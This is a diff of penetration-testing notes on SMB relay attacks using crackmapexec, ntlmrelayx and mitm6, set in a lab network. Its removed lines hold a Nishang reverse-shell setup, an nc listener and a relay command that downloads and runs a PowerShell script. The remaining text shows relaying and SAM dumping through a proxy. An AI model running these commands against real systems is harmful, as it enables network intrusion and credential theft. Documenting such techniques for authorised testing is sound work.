@@ -76,7 +76,7 @@ crackmapexec smb 192.168.71.0/24
 Validate account rights:
 
 ```bash
-crackmapexec smb 192.168.71.0/24 -u 'jordan' -p 'Password1'
+crackmapexec smb 192.168.71.0/24 -u '<user>' -p '<password>'
 ```
 
 <figure><img src="../.gitbook/assets/image (1680).png" alt="Validating SMB access with recovered credentials"><figcaption></figcaption></figure>
@@ -99,37 +99,23 @@ ntlmrelayx.py -tf targets.txt -smb2support
 
 <figure><img src="../.gitbook/assets/image (1682).png" alt="Successful SMB relay output"><figcaption></figcaption></figure>
 
-## Command Execution through Relay
+## Command Execution Validation through Relay
 
-Prepare a PowerShell script:
-
-```bash
-cp /opt/nishang/Shells/Invoke-PowerShellTCP.ps1 .
-mv Invoke-PowerShellTCP.ps1 PS.ps1
-```
-
-Append the reverse shell call to the script:
-
-```powershell
-Invoke-PowerShellTcp -Reverse -IPAddress 192.168.71.128 -Port 4646
-```
-
-Serve the file and start the listener:
+When command execution is in scope, validate the relay with a low-impact command first:
 
 ```bash
-python3 -m http.server 8000
-rlwrap nc -nlvp 4646
+ntlmrelayx.py -tf targets.txt -smb2support -c "whoami"
 ```
 
-Relay with a PowerShell command:
+For a clearer proof, write the execution context to a temporary file on the relay target:
 
 ```bash
-ntlmrelayx.py -tf targets.txt -smb2support -c "powershell IEX(New-Object Net.WebClient).downloadString('http://192.168.71.143:8000/PS.ps1')"
+ntlmrelayx.py -tf targets.txt -smb2support -c "cmd /c whoami > C:\Windows\Temp\relay-check.txt"
 ```
 
 <figure><img src="../.gitbook/assets/image (1684).png" alt="ntlmrelayx executing a PowerShell command"><figcaption></figcaption></figure>
 
-<figure><img src="../.gitbook/assets/image (1686).png" alt="Reverse shell received after SMB relay"><figcaption></figcaption></figure>
+<figure><img src="../.gitbook/assets/image (1686).png" alt="SMB relay command execution validation"><figcaption></figcaption></figure>
 
 ## IPv6 Variant with mitm6
 
@@ -152,7 +138,7 @@ ntlmrelayx.py -6 -wh 192.168.71.128 -t smb://192.168.71.151 -socks -debug -smb2s
 Use the relay through the proxy:
 
 ```bash
-proxychains cme smb 192.168.71.151 -u 'JORDAN' -p 'password12345678' -d 'J0RDAN' --sam
+proxychains cme smb 192.168.71.151 -u '<user>' -p '<password>' -d '<domain>' --sam
 ```
 
 ## Key Points
